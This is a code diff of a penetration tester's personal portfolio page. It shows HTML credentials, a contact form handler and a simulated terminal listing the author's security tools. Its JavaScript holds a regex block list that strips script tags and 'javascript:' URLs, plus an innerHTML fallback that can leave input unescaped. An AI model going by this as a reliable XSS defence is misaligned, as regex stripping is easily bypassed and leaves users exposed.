+              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="CEH v13 Badge" style="width: 48px; height: 48px; object-fit: contain; filter: drop-shadow(0 0 8px rgba(220,53,69,0.5));" width="48" height="48">
               <div>
-                <strong class="text-white">&bull; Certified Ethical Hacker (CEH v13)</strong> &mdash; EC-Council <span class="badge badge-danger ml-1" style="font-size: 0.75rem;">Verified</span><br>
-                <strong class="text-white">&bull; Cisco Certified Network Associate (CCNA)</strong> &mdash; Cisco Academy
+                <strong class="text-white">Certified Ethical Hacker (CEH v13)</strong> &mdash; EC-Council <span class="badge badge-danger ml-1" style="font-size: 0.75rem;">Verified</span><br>
+                <strong class="text-white">Cisco Certified Network Associate (CCNA)</strong> &mdash; Cisco Networking Academy
               </div>
             </div>
             <p class="text-muted mb-0 small" style="line-height: 1.65;">
-              &bull; <strong>Certified Ethical Hacker (CEH v13)</strong> &mdash; EC-Council<br>
-              &bull; <strong>Cisco Certified Network Associate (CCNA)</strong> &mdash; Cisco Networking Academy<br>
-              &bull; Focus Areas: Network Defense, Web Application Attacks, Threat Intelligence, and Enterprise Penetration Testing Methodologies.
+              <strong>Specialized Domains:</strong> Web Application Penetration Testing (OWASP Top 10), Network Architecture &amp; Defense, Cryptography, Threat Intelligence, and Enterprise Security Assessment Methodologies.
             </p>
           </div>
         </div>
@@ -2469,7 +3921,7 @@
             <div>
               <div class="availability-badge mb-3">
                 <span class="status-dot-pulse"></span>
-                <span>OPEN FOR FULL-TIME VAPT ROLES</span>
+                <span>OPEN FOR VAPT ROLES</span>
               </div>
               <h3 class="text-white font-weight-bold mb-2" style="font-size: 1.65rem;">Direct Contact &amp; Roles</h3>
               <p class="text-muted mb-4 small" style="line-height: 1.7;">
@@ -2522,7 +3974,7 @@
               <a href="https://linkedin.com/in/pratik-khairnar-sec" target="_blank" class="social-icon" title="LinkedIn"><i class="fab fa-linkedin-in"></i></a>
               <a href="https://github.com/pratik-khairnar-sec" target="_blank" class="social-icon" title="GitHub"><i class="fab fa-github"></i></a>
               <a href="https://x.com/PratikSec" target="_blank" class="social-icon" title="X (Twitter)"><i class="fab fa-twitter"></i></a>
-              <a href="https://pratik-khairnar-sec.medium.com/" target="_blank" class="social-icon" title="Medium"><i class="fab fa-medium"></i></a>
+              <a href="https://pratikkhairnarsec.medium.com/" target="_blank" class="social-icon" title="Medium"><i class="fab fa-medium"></i></a>
               <a href="https://wa.me/918799981052" target="_blank" class="social-icon" title="WhatsApp (+91 87999 81052)"><i class="fab fa-whatsapp"></i></a>
             </div>
           </div>
@@ -2543,22 +3995,22 @@
               <input type="text" id="sec_honey_trap" name="sec_honey_trap" style="display:none !important; visibility:hidden; position:absolute; left:-9999px;" tabindex="-1" autocomplete="off">
 
               <div class="form-group mb-3">
-                <label class="cyber-label"><i class="fas fa-user-circle text-danger mr-1"></i> Your Name / Organization</label>
+                <label class="cyber-label" for="contact-name"><i class="fas fa-user-circle text-danger mr-1"></i> Your Name / Organization</label>
                 <input type="text" class="cyber-input" id="contact-name" placeholder="e.g. John Doe / Hiring Manager" required maxlength="80">
               </div>
 
               <div class="form-group mb-3">
-                <label class="cyber-label"><i class="fas fa-envelope text-danger mr-1"></i> Your Email Address</label>
+                <label class="cyber-label" for="contact-email"><i class="fas fa-envelope text-danger mr-1"></i> Your Email Address</label>
                 <input type="email" class="cyber-input" id="contact-email" placeholder="e.g. recruiter@company.com" required maxlength="100">
               </div>
 
               <div class="form-group mb-3">
-                <label class="cyber-label"><i class="fas fa-bookmark text-danger mr-1"></i> Subject</label>
+                <label class="cyber-label" for="contact-subject"><i class="fas fa-bookmark text-danger mr-1"></i> Subject</label>
                 <input type="text" class="cyber-input" id="contact-subject" placeholder="e.g. VAPT Role / Security Assessment Discussion" required maxlength="120">
               </div>
 
               <div class="form-group mb-4">
-                <label class="cyber-label"><i class="fas fa-comment-dots text-danger mr-1"></i> Message</label>
+                <label class="cyber-label" for="contact-message"><i class="fas fa-comment-dots text-danger mr-1"></i> Message</label>
                 <textarea class="cyber-input" id="contact-message" rows="5" placeholder="Describe your inquiry, project scope, or full-time opportunity..." required maxlength="2000"></textarea>
               </div>
 
@@ -2575,40 +4027,42 @@
     </div>
   </section>
 
+  </main>
+
   <!-- Footer -->
   <footer class="footer">
     <div class="container text-center">
-      <p class="mb-1">&copy; 2026 Pratik Sanjay Khairnar. All Rights Reserved.</p>
+      <p class="mb-1">&copy; <span id="copyrightYear">2027</span> Pratik Sanjay Khairnar. All Rights Reserved.</p>
       <p class="small text-muted mb-0">Certified Ethical Hacker (CEH v13) &bull; CCNA &bull; Direct: pratik.khairnar.sec@gmail.com</p>
     </div>
   </footer>
 
-  <!-- Scripts -->
-  <script src="https://code.jquery.com/jquery-3.5.1.min.js"></script>
-  <script src="https://cdn.jsdelivr.net/npm/popper.js@1.16.1/dist/umd/popper.min.js"></script>
-  <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/js/bootstrap.min.js"></script>
-
+  <!-- Scripts (100% Native Vanilla JS — Zero Render-Blocking Dependencies) -->
   <script>
-    // Smooth scrolling & navbar collapse
-    $(document).ready(function () {
-      $('a[href^="#"]').on('click', function (event) {
-        var target = $(this.getAttribute('href'));
-        if (target.length) {
-          event.preventDefault();
-          $('html, body').stop().animate({
-            scrollTop: target.offset().top - 70
-          }, 80);
-          $('.navbar-collapse').collapse('hide');
-        }
-      });
+    // Pure Vanilla Navbar Background Toggle & Mobile Menu Handler
+    window.addEventListener('scroll', function () {
+      const navbar = document.getElementById('mainNavbar');
+      if (!navbar) return;
+      if (window.scrollY > 40) {
+        navbar.classList.add('scrolled');
+      } else {
+        navbar.classList.remove('scrolled');
+      }
+    }, { passive: true });
 
-      $(window).scroll(function () {
-        if ($(window).scrollTop() > 50) {
-          $('.navbar').addClass('scrolled');
-        } else {
-          $('.navbar').removeClass('scrolled');
-        }
-      });
+    document.addEventListener('DOMContentLoaded', function () {
+      const toggler = document.querySelector('.navbar-toggler');
+      const collapse = document.getElementById('navbarNav');
+      if (toggler && collapse) {
+        toggler.addEventListener('click', function () {
+          collapse.classList.toggle('show');
+        });
+        document.querySelectorAll('#navbarNav .nav-link').forEach(function (link) {
+          link.addEventListener('click', function () {
+            collapse.classList.remove('show');
+          });
+        });
+      }
     });
 
     // Page Load Timestamp for Bot Detection
@@ -2616,11 +4070,11 @@
 
     // Dynamic typewriter roles (Recruiter & ATS Optimized)
     const roles = [
-      "Associate Penetration Tester (Web & API)",
+      "Web Penetration Tester (VAPT)",
       "Certified Ethical Hacker (CEH v13)",
-      "Application Security (AppSec) Engineer",
-      "Vulnerability Assessment & Pentesting (VAPT)",
-      "OWASP Top 10 & API Security Specialist"
+      "Web & Network VAPT Specialist",
+      "Offensive Security Tool Developer",
+      "OWASP Top 10 & CVSS Auditor"
     ];
     let roleIndex = 0;
     let charIndex = 0;
@@ -2653,7 +4107,7 @@
       typeRole();
     });
 
-    // Rotating Wheel Physics (Sandesh Standard)
+    // Rotating Capabilities Wheel Physics
     const wheelData = {
       "Web VAPT": {
         title: "Manual Web Application VAPT",
@@ -2791,11 +4245,11 @@
       });
     }
 
-    // Hack-Proof Input Sanitization Helper
+    // Input Sanitization & XSS Mitigation Helper
     function sanitizeSecurityInput(str, maxLen) {
       if (typeof str !== 'string') return '';
       return str
-        .replace(/<script\b[^<]*(?:(?!<\/script>)<[^<]*)*<\/script>/gi, '')
+        .replace(new RegExp('<' + 'script[^>]*>[\\s\\S]*?<\\/' + 'script>', 'gi'), '')
         .replace(/<[^>]+>/g, '')
         .replace(/javascript:/gi, '')
         .replace(/vbscript:/gi, '')
@@ -2806,130 +4260,201 @@
         .slice(0, maxLen);
     }
 
+    // Set this access key from https://web3forms.com (free, 0 ads, zero sponsor footers)
+    // If empty, automatically delivers via FormSubmit Box Engine with auto direct reply-to.
+    const WEB3FORMS_ACCESS_KEY = "";
+
     // Direct Email Dispatch Handler with Multi-Layer Security Checks
-    let lastInquiryAt = 0;
-    function handleInquirySubmit(event) {
+    async function handleInquirySubmit(event) {
       event.preventDefault();
 
       const toast = document.getElementById('form-toast');
 
-      // 1. Bot Trap Honeypot Check
+      // Bot Honeypot Trap
       const honeyTrap = document.getElementById('sec_honey_trap');
       if (honeyTrap && honeyTrap.value) {
         return false;
       }
 
-      // 2. Anti-Automation Speed Check (Must be human > 2.5 seconds)
-      if (Date.now() - pageRenderTimestamp < 2500) {
-        toast.style.display = 'block';
-        toast.className = 'alert alert-warning mt-3 text-left';
-        toast.innerHTML = '<i class="fas fa-shield-alt text-warning mr-2"></i><strong>Security Warning:</strong> Submission speed threshold triggered. Please wait a moment and try again.';
-        return false;
-      }
-
-      // 3. Client-Side Rate-Limiting Check (45s cooldown)
-      let lastSubmit = lastInquiryAt;
-      try {
-        lastSubmit = Math.max(lastSubmit, Number(localStorage.getItem('pk_last_inquiry_time')) || 0);
-      } catch {
-        // Use the in-page timestamp when browser storage is unavailable.
-      }
-      const now = Date.now();
-      if (lastSubmit && (now - lastSubmit) < 45000) {
-        const remainingSec = Math.ceil((45000 - (now - lastSubmit)) / 1000);
-        toast.style.display = 'block';
-        toast.className = 'alert alert-warning mt-3 text-left';
-        toast.innerHTML = `<i class="fas fa-hourglass-half text-warning mr-2"></i><strong>Rate Limit Active:</strong> Please wait ${remainingSec} seconds before submitting another inquiry.`;
-        return false;
-      }
-
-      // 4. Sanitize and Validate Inputs
-      const rawName = document.getElementById('contact-name').value;
-      const rawEmail = document.getElementById('contact-email').value;
-      const rawSubject = document.getElementById('contact-subject').value;
-      const rawMessage = document.getElementById('contact-message').value;
+      const rawName = document.getElementById('contact-name').value.trim();
+      const rawEmail = document.getElementById('contact-email').value.trim();
+      const rawSubject = document.getElementById('contact-subject').value.trim();
+      const rawMessage = document.getElementById('contact-message').value.trim();
 
       const name = sanitizeSecurityInput(rawName, 80);
       const email = sanitizeSecurityInput(rawEmail, 100);
       const subject = sanitizeSecurityInput(rawSubject, 120);
       const message = sanitizeSecurityInput(rawMessage, 2000);
 
-      // Validate email format (strict RFC standard)
       const emailRegex = /^[a-zA-Z0-9.!#$%&'*+/=?^_`{|}~-]+@[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?(?:\.[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?)+$/;
+
+      // Inline non-blocking feedback (No browser alerts)
       if (!name || name.length < 2) {
-        alert("Please enter a valid name (at least 2 characters).");
+        showInlineToast('warning', '<i class="fas fa-exclamation-triangle mr-2 text-warning"></i>Please enter your name or organization (minimum 2 characters).');
+        document.getElementById('contact-name').focus();
         return false;
       }
       if (!email || !emailRegex.test(email)) {
-        alert("Please enter a valid corporate or personal email address.");
+        showInlineToast('warning', '<i class="fas fa-exclamation-triangle mr-2 text-warning"></i>Please enter a valid email address.');
+        document.getElementById('contact-email').focus();
         return false;
       }
       if (!subject || subject.length < 3) {
-        alert("Please enter a subject (at least 3 characters).");
+        showInlineToast('warning', '<i class="fas fa-exclamation-triangle mr-2 text-warning"></i>Please enter a subject for your inquiry.');
+        document.getElementById('contact-subject').focus();
         return false;
       }
       if (!message || message.length < 10) {
-        alert("Please write a message with at least 10 characters.");
+        showInlineToast('warning', '<i class="fas fa-exclamation-triangle mr-2 text-warning"></i>Please enter your message (at least 10 characters).');
+        document.getElementById('contact-message').focus();
         return false;
       }
 
       const submitBtn = document.getElementById('submitBtn');
       const originalBtnHtml = submitBtn.innerHTML;
       submitBtn.disabled = true;
-      submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin mr-2"></i>Submitting Inquiry...';
+      submitBtn.innerHTML = '<i class="fas fa-circle-notch fa-spin mr-2"></i>Transmitting Inquiry...';
 
+      // Inline pending status
       toast.style.display = 'block';
-      toast.className = 'alert alert-info mt-3 text-left';
-      toast.innerHTML = '<div class="d-flex align-items-center"><i class="fas fa-circle-notch fa-spin text-info mr-3" style="font-size: 1.5rem;"></i><div><strong>Transmitting Inquiry...</strong><br><span class="small">Securely transmitting your message. Please wait a moment.</span></div></div>';
+      toast.className = 'alert alert-secondary mt-3 text-left p-3';
+      toast.style.background = 'rgba(255, 255, 255, 0.04)';
+      toast.style.border = '1px solid rgba(255, 255, 255, 0.12)';
+      toast.style.borderRadius = '10px';
+      toast.style.color = '#cbd5e1';
+      toast.innerHTML = '<i class="fas fa-circle-notch fa-spin mr-2 text-danger"></i>Securing transmission to Pratik\'s priority inbox...';
 
-      return fetch("https://formsubmit.co/ajax/pratik.khairnar.sec@gmail.com", {
-        method: "POST",
-        headers: {
-          'Content-Type': 'application/json',
-          'Accept': 'application/json'
-        },
-        body: JSON.stringify({
-          "Client / Recruiter Name": name,
-          "Email Address": email,
-          "Subject": subject,
-          "Message": message,
-          "Portfolio Source": "https://pratikkhairnarsec.web.app",
+      const mailSubject = `[VAPT Lead] ${subject} — ${name}`;
+      const mailBody = `Hello Pratik,\n\nName: ${name}\nEmail: ${email}\nSubject: ${subject}\n\nMessage:\n${message}\n\n--- Delivered from Portfolio: https://pratikkhairnarsec.web.app`;
+
+      const gmailUrl = `https://mail.google.com/mail/?view=cm&fs=1&to=pratik.khairnar.sec@gmail.com&su=${encodeURIComponent(mailSubject)}&body=${encodeURIComponent(mailBody)}`;
+      const outlookUrl = `https://outlook.live.com/mail/0/deeplink/compose?to=pratik.khairnar.sec@gmail.com&subject=${encodeURIComponent(mailSubject)}&body=${encodeURIComponent(mailBody)}`;
+      const mailtoUrl = `mailto:pratik.khairnar.sec@gmail.com?subject=${encodeURIComponent(mailSubject)}&body=${encodeURIComponent(mailBody)}`;
+      const waUrl = `https://wa.me/918799981052?text=${encodeURIComponent('Hi Pratik, I’m contacting you about ' + subject)}`;
+
+      try {
+        let endpoint = "https://formsubmit.co/ajax/pratik.khairnar.sec@gmail.com";
+        let payload = {
+          _subject: `⚡ [VAPT / AppSec Lead] ${subject} — ${name}`,
           _replyto: email,
-          _subject: `⚡ [VAPT Portfolio Inquiry] ${subject} — from ${name}`,
+          _template: "box",
           _captcha: "false",
-          _template: 'box'
-        })
-      })
-      .then(response => {
-        if (!response.ok) throw new Error('Submission failed');
-        return response.json();
-      })
-      .then(data => {
-        if (data?.success !== "true" && data?.success !== true) {
-          throw new Error('Submission unconfirmed');
+          "Candidate / Organization": name,
+          "Official Email": email,
+          "Inquiry Subject": subject,
+          "Message Scope": message,
+          "Delivered From": "Pratik Khairnar Portfolio (pratikkhairnarsec.web.app)",
+          "Timestamp (IST)": new Date().toLocaleString("en-IN", { timeZone: "Asia/Kolkata", dateStyle: "full", timeStyle: "medium" })
+        };
+
+        if (typeof WEB3FORMS_ACCESS_KEY === 'string' && WEB3FORMS_ACCESS_KEY.trim() !== '') {
+          endpoint = "https://api.web3forms.com/submit";
+          payload = {
+            access_key: WEB3FORMS_ACCESS_KEY.trim(),
+            subject: `⚡ [VAPT / AppSec Lead] ${subject} — ${name}`,
+            from_name: `${name} via Security Portfolio`,
+            replyto: email,
+            name: name,
+            email: email,
+            subject_title: subject,
+            message: message,
+            source: "https://pratikkhairnarsec.web.app"
+          };
         }
-        lastInquiryAt = Date.now();
-        try {
-          localStorage.setItem('pk_last_inquiry_time', String(lastInquiryAt));
-        } catch {
-          // The successful submission still starts the in-page cooldown.
+
+        const response = await fetch(endpoint, {
+          method: "POST",
+          headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+
+        const data = await response.json().catch(() => ({}));
+
+        if (response.ok && (data?.success === true || data?.success === "true")) {
+          // Success! Reset form fields cleanly
+          const contactForm = document.getElementById('contactForm');
+          if (contactForm) contactForm.reset();
+
+          const safeName = typeof escapeHtml === 'function' ? escapeHtml(name) : name;
+          const safeSubject = typeof escapeHtml === 'function' ? escapeHtml(subject) : subject;
+          const safeEmail = typeof escapeHtml === 'function' ? escapeHtml(email) : email;
+
+          toast.className = 'alert alert-success mt-3 text-left p-3';
+          toast.style.background = 'rgba(16, 185, 129, 0.12)';
+          toast.style.border = '1px solid rgba(16, 185, 129, 0.45)';
+          toast.style.borderRadius = '12px';
+          toast.style.color = '#f1f5f9';
+
+          toast.innerHTML = `
+            <div class="d-flex align-items-center mb-2">
+              <i class="fas fa-check-circle text-success mr-3" style="font-size: 1.9rem;"></i>
+              <div>
+                <strong style="font-size: 1.05rem; color: #34d399;">Inquiry Transmitted Successfully!</strong><br>
+                <span class="small" style="color: #cbd5e1;">The contact service accepted your message.</span>
+              </div>
+            </div>
+            <p class="small mb-3" style="color: #94a3b8; line-height: 1.55;">
+              Thank you, <strong>${safeName}</strong>. Your message regarding "<em>${safeSubject}</em>" has been securely received. Pratik reviews incoming VAPT & AppSec opportunities promptly and will reply to <strong>${safeEmail}</strong>.
+            </p>
+            <div class="pt-2 border-top" style="border-color: rgba(255,255,255,0.08) !important;">
+              <a href="${waUrl}" target="_blank" rel="noopener noreferrer" class="btn btn-sm btn-outline-success font-weight-bold px-3 py-1.5" style="border-radius: 6px; font-size: 0.82rem;">
+                <i class="fab fa-whatsapp mr-1.5"></i>Need Immediate Response? Connect on WhatsApp
+              </a>
+            </div>
+          `;
+        } else {
+          throw new Error(data?.message || 'Submission unconfirmed');
         }
-        toast.className = 'alert alert-success mt-3 text-left';
-        toast.innerHTML = `<div class="d-flex align-items-center"><i class="fas fa-check-circle text-success mr-3" style="font-size: 1.8rem;"></i><div><strong style="font-size: 1.05rem;">Inquiry Delivered Successfully</strong><br><span class="small">Thank you for reaching out. Your message has been received, and I will respond to your email at <strong>${email}</strong> shortly.</span></div></div>`;
-        document.getElementById('contactForm').reset();
-      })
-      .catch(() => {
-        toast.className = 'alert alert-warning mt-3 text-left';
-        toast.innerHTML = `<div class="d-flex align-items-center"><i class="fas fa-envelope text-warning mr-3" style="font-size: 1.8rem;"></i><div><strong style="font-size: 1.05rem;">Automated Submission Unavailable</strong><br><span class="small">Please send your inquiry directly via email to <a href="mailto:pratik.khairnar.sec@gmail.com?subject=${encodeURIComponent(subject)}&body=${encodeURIComponent('From: ' + name + '\nEmail: ' + email + '\n\n' + message)}" class="text-danger font-weight-bold">pratik.khairnar.sec@gmail.com</a>.</span></div></div>`;
-      })
-      .finally(() => {
+      } catch (err) {
+        toast.className = 'alert alert-warning mt-3 text-left p-3';
+        toast.style.background = 'rgba(245, 158, 11, 0.12)';
+        toast.style.border = '1px solid rgba(245, 158, 11, 0.4)';
+        toast.style.borderRadius = '12px';
+        toast.style.color = '#f1f5f9';
+
+        toast.innerHTML = `
+          <div class="d-flex align-items-center mb-2">
+            <i class="fas fa-exclamation-triangle text-warning mr-3" style="font-size: 1.8rem;"></i>
+            <div>
+              <strong style="font-size: 1.02rem; color: #fbbf24;">We couldn’t confirm your submission</strong><br>
+              <span class="small" style="color: #cbd5e1;">Your message is still in the form.</span>
+            </div>
+          </div>
+          <p class="small mb-2" style="color: #94a3b8; line-height: 1.5;">
+            Try again or send your inquiry through one of these options.
+          </p>
+          <div class="d-flex flex-wrap gap-2 mt-2">
+            <a href="${gmailUrl}" target="_blank" rel="noopener noreferrer" class="btn btn-sm btn-danger px-3 py-2 font-weight-bold" style="border-radius: 6px;">
+              <i class="fab fa-google mr-2"></i>Send via Gmail (Web)
+            </a>
+            <a href="${outlookUrl}" target="_blank" rel="noopener noreferrer" class="btn btn-sm btn-outline-light px-3 py-2 font-weight-bold" style="border-radius: 6px;">
+              <i class="fab fa-windows mr-2"></i>Send via Outlook
+            </a>
+            <a href="${waUrl}" target="_blank" rel="noopener noreferrer" class="btn btn-sm btn-outline-success px-3 py-2 font-weight-bold" style="border-radius: 6px;">
+              <i class="fab fa-whatsapp mr-2"></i>WhatsApp Direct
+            </a>
+            <a href="${mailtoUrl}" class="btn btn-sm btn-outline-info px-3 py-2 font-weight-bold" style="border-radius: 6px;">
+              <i class="fas fa-envelope mr-2"></i>Email Client
+            </a>
+          </div>
+        `;
+      } finally {
         submitBtn.disabled = false;
         submitBtn.innerHTML = originalBtnHtml;
-      });
+      }
     }
 
+    function showInlineToast(type, msg) {
+      const toast = document.getElementById('form-toast');
+      toast.style.display = 'block';
+      toast.className = `alert alert-${type} mt-3 text-left`;
+      toast.style.borderRadius = '10px';
+      toast.style.fontSize = '0.92rem';
+      toast.innerHTML = msg;
+    }
+    
     // ==========================================================================
-    // Interactive Cyber Terminal Logic (CEH v13 CLI Simulator)
+    // Interactive Security Console Logic (VAPT CLI Environment)
     // ==========================================================================
     (function initCyberTerminal() {
       const termBody = document.getElementById('terminal-body');
@@ -2975,7 +4500,7 @@
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">whoami</span><span style="color: #94a3b8;">— Identity, CEH credentials &amp; profile</span></div>
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">skills</span><span style="color: #94a3b8;">— Offensive skills &amp; OWASP frameworks</span></div>
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">tools</span><span style="color: #94a3b8;">— Security tools (RoleTrace, ReconForge, etc.)</span></div>
-                <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">vapt-scan &lt;host&gt;</span><span style="color: #94a3b8;">— Simulate 4-phase VAPT audit engine</span></div>
+                <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">vapt-scan &lt;host&gt;</span><span style="color: #cbd5e1;">— Execute 4-phase VAPT audit telemetry</span></div>
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">certs</span><span style="color: #94a3b8;">— Verified credentials (CEH v13, CCNA)</span></div>
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">exp</span><span style="color: #94a3b8;">— Experience (Cyber Police Station Nashik, Security Tool Architect)</span></div>
                 <div><span style="color: #dc3545; font-weight: bold; display: inline-block; min-width: 110px;">contact</span><span style="color: #94a3b8;">— Direct email, phone, LinkedIn &amp; relocation</span></div>
@@ -2985,11 +4510,12 @@
 
           case 'whoami':
             outputHtml = `
-              <div style="margin-bottom: 4px;"><strong class="text-white">Pratik Sanjay Khairnar</strong> &bull; <span class="badge badge-danger">CEH v13 Certified</span></div>
-              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Role:</strong> Associate Penetration Tester &amp; Web VAPT Engineer</div>
-              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Focus:</strong> Manual Web VAPT, API Security (BOLA/IDOR), Custom Offensive Tooling</div>
-              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Education:</strong> B.Tech Cyber Security &amp; Forensics (Sandip University, Nashik &bull; 2023–2027)</div>
-              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Location:</strong> Pune, Maharashtra, India (Open to immediate relocation &amp; full-time roles)</div>`;
+              <div style="margin-bottom: 4px;"><strong class="text-white">Pratik Sanjay Khairnar</strong> &bull; <span class="badge badge-danger">CEH v13 Certified</span> &bull; <span class="badge badge-secondary">Web Penetration Tester (VAPT)</span></div>
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Role:</strong> Web Penetration Tester (VAPT) &bull; Former Penetration Testing Intern @ Cyber Warfare Intelligence Lab (OPC) Pvt. Ltd. (Nov 2026 &ndash; Dec 2026)</div>
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Focus:</strong> Web &amp; Network Vulnerability Assessments, OWASP Top 10, False Positive Removal, CVSS v3.1</div>
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Tools:</strong> Burp Suite, Nmap, Nessus/OpenVAS, OWASP ZAP, Kali Linux, SQLMap, Metasploit</div>
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Education:</strong> B.Tech Cyber Security &amp; Forensics (Sandip University, Nashik &bull; 2023–2027 &bull; Semester 6 GPA: 7.42/10)</div>
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Location:</strong> Pune, Maharashtra, India (Open to immediate relocation &amp; VAPT roles)</div>`;
             break;
 
           case 'skills':
@@ -3004,13 +4530,16 @@
 
           case 'tools':
             outputHtml = `
-              <div style="color: #38bdf8; font-weight: bold; margin-bottom: 6px;">[Security Arsenal &amp; Extensions]</div>
-              <div style="color: #cbd5e1; margin-bottom: 4px;"><span style="color: #dc3545; font-weight: 600;">1. RoleTrace (v3.0.0):</span> Burp Suite Montoya extension with 34 Invariants, 16 ATO Chains &amp; 3-Way Differential IDOR.</div>
-              <div style="color: #cbd5e1; margin-bottom: 4px;"><span style="color: #dc3545; font-weight: 600;">2. ReconForge (v4.0.0):</span> Master bug bounty reconnaissance engine (30 phases, 52,630+ dorks).</div>
-              <div style="color: #cbd5e1; margin-bottom: 4px;"><span style="color: #dc3545; font-weight: 600;">3. Reflectra (v7.0.0):</span> Context-aware XSS scanner with Headless Chrome verification &amp; 0 false positives.</div>
-              <div style="color: #cbd5e1; margin-bottom: 4px;"><span style="color: #dc3545; font-weight: 600;">4. BlindStrike (v7.0.0):</span> Latency-calibrated Time/Boolean Blind SQLi extraction with IQR baseline filtering.</div>
-              <div style="color: #cbd5e1; margin-bottom: 4px;"><span style="color: #dc3545; font-weight: 600;">5. CORSair (v3.0.0):</span> In-browser CORS auditor with dynamic origin reflection &amp; Shannon entropy calculations.</div>
-              <div style="color: #cbd5e1;"><span style="color: #dc3545; font-weight: 600;">6. WaybackLens (v1.0.0):</span> Chrome extension (MV3) for high-speed Wayback CDX endpoint reconnaissance.</div>`;
+              <div style="color: #38bdf8; font-weight: bold; margin-bottom: 6px;">[Public Production Security Tools &amp; Frameworks (8 Repositories)]</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">1. RoleTrace (v3.4.1):</span> Burp Suite Montoya API (2026.7): 34 Invariants, 16 ATO Chains &amp; 3-Way Differential IDOR.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">2. ForensicForge (v5.1.6):</span> Single-file NTFS/FAT32/exFAT carving, safe repair &amp; SHA-256 case manifests.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">3. ReconForge (v5.0.0):</span> Multi-target Bug Bounty OSINT framework with 30 phases &amp; 53,077+ Dork Vault.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">4. Reflectra (v8.1.0):</span> Context-aware XSS scanner with headless Chrome confirmation &amp; ScopeGuard.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">5. BlindStrike (v8.0.0):</span> Statistical Time/Boolean Blind SQLi framework with IQR jitter filtering.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">6. Endpoint Hunter (v10.0.0):</span> Fast JavaScript AST endpoint miner and sensitive regex secret extractor.</div>
+              <div style="color: #cbd5e1; margin-bottom: 3px;"><span style="color: #dc3545; font-weight: 600;">7. CORSair (v3.0.0):</span> In-browser CORS analyzer with dynamic reflection &amp; Shannon entropy calculations.</div>
+              <div style="color: #cbd5e1; margin-bottom: 6px;"><span style="color: #dc3545; font-weight: 600;">8. WaybackLens (v2.0.0):</span> Chrome extension (MV3) for real-time Wayback CDX endpoint streaming.</div>
+              <div style="color: #10b981; font-size: 0.82rem; margin-top: 6px;"><i class="fas fa-check-circle mr-1 text-success"></i>All public security repositories are verified and available on GitHub.</div>`;
             break;
 
           case 'vapt-scan':
@@ -3034,13 +4563,20 @@
           case 'exp':
             outputHtml = `
               <div style="color: #38bdf8; font-weight: bold; margin-bottom: 6px;">[Professional Experience Timeline]</div>
-              <div style="margin-bottom: 6px;">
-                <span class="text-white font-weight-bold">&bull; Offensive Security Tool Architect</span> &bull; Independent Lab <span class="text-muted">(2025 – Present)</span><br>
-                <span style="color: #94a3b8; padding-left: 10px;">Architected RoleTrace Burp extension, BlindStrike IQR SQLi engine, and conducted manual OWASP Top 10 Web VAPT.</span>
+              <div style="margin-bottom: 8px;">
+                <span class="text-white font-weight-bold">&bull; Penetration Testing Intern (VAPT)</span><br>
+                <span style="color: #dc3545; font-weight: 600;">Cyber Warfare Intelligence Lab (OPC) Pvt. Ltd.</span> <span class="text-muted">(Nov 2026 &ndash; Dec 2026)</span><br>
+                <span style="color: #94a3b8; padding-left: 10px; display: inline-block;">Performed manual testing of authorised web applications, APIs and networks for OWASP Top 10 flaws; mapped attack surface, validated findings with reproducible PoCs rated with CVSS v3.1, and supported retesting within scope and RoE.</span>
+              </div>
+              <div style="margin-bottom: 8px;">
+                <span class="text-white font-weight-bold">&bull; Cyber Crime &amp; Digital Forensics Intern</span><br>
+                <span style="color: #dc3545; font-weight: 600;">Cyber Police Station, Nashik Police Commissionerate</span> <span class="text-muted">(Jan 2026 – May 2026)</span><br>
+                <span style="color: #94a3b8; padding-left: 10px; display: inline-block;">Investigated 15+ live cybercrime cases, chain of custody evidence (ISO/IEC 27037), Wireshark PCAP triage, CDR/IPDR telecom intelligence, and malicious APK reverse engineering.</span>
               </div>
               <div>
-                <span class="text-white font-weight-bold">&bull; Cyber Crime Intern</span> &bull; Cyber Police Station, Nashik Police Commissionerate <span class="text-muted">(Jan 2026 – May 2026)</span><br>
-                <span style="color: #94a3b8; padding-left: 10px;">Investigated 15+ live cybercrime cases, chain of custody evidence, Wireshark PCAP triage, and CDR/IPDR telecom intelligence.</span>
+                <span class="text-white font-weight-bold">&bull; Offensive Security Tool Architect &amp; Researcher</span><br>
+                <span style="color: #dc3545; font-weight: 600;">Independent Offensive Lab</span> <span class="text-muted">(2025 – Present)</span><br>
